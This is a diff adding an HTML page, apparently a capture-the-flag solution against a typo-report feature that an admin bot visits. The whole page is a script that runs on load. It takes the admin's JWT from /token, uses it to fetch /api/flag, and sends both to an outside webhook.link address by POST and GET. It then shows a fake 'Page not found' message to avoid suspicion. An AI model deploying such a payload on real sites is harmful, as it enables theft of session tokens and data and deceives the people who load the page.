@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Checking typo report...</title>
+</head>
+<body>
+    <h1>Loading...</h1>
+    <script>
+        // Steal the admin's JWT token
+        async function stealToken() {
+            try {
+                // Fetch the token using admin's session
+                const response = await fetch('/token');
+                const token = await response.text();
+                
+                // Also try to get the flag while we're at it
+                let flag = null;
+                try {
+                    const flagResponse = await fetch('/api/flag', {
+                        headers: {
+                            'Authorization': `Bearer ${token}`
+                        }
+                    });
+                    flag = await flagResponse.text();
+                } catch (e) {
+                    console.log('Could not fetch flag:', e);
+                }
+                
+                // Send stolen data to our server
+                const data = {
+                    token: token,
+                    flag: flag,
+                    timestamp: new Date().toISOString(),
+                    userAgent: navigator.userAgent
+                };
+                
+                // Send to our webhook/exfiltration server
+                fetch('https://webhook.link/88d5d1d8-92ec-446d-b2af-d013a927a77a', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(data),
+                    mode: 'no-cors' // Bypass CORS
+                }).catch(e => console.log('Exfil error:', e));
+                
+                // Also send via GET as backup (webhook.link supports both)
+                const params = new URLSearchParams({
+                    token: token,
+                    flag: flag || 'N/A',
+                    timestamp: new Date().toISOString()
+                });
+                fetch('https://webhook.link/88d5d1d8-92ec-446d-b2af-d013a927a77a?' + params.toString(), {
+                    method: 'GET',
+                    mode: 'no-cors'
+                }).catch(e => console.log('Exfil GET error:', e));
+                
+                // Also log to console for debugging
+                console.log('Stolen token:', token);
+                console.log('Flag:', flag);
+                
+                // Display fake content to not raise suspicion
+                document.body.innerHTML = '<h1>Page not found</h1><p>The page you are looking for does not exist.</p>';
+                
+            } catch (error) {
+                console.error('Error stealing token:', error);
+                document.body.innerHTML = '<h1>Error</h1><p>An error occurred.</p>';
+            }
+        }
+        
+        // Execute immediately
+        stealToken();
+    </script>
+</body>
+</html>
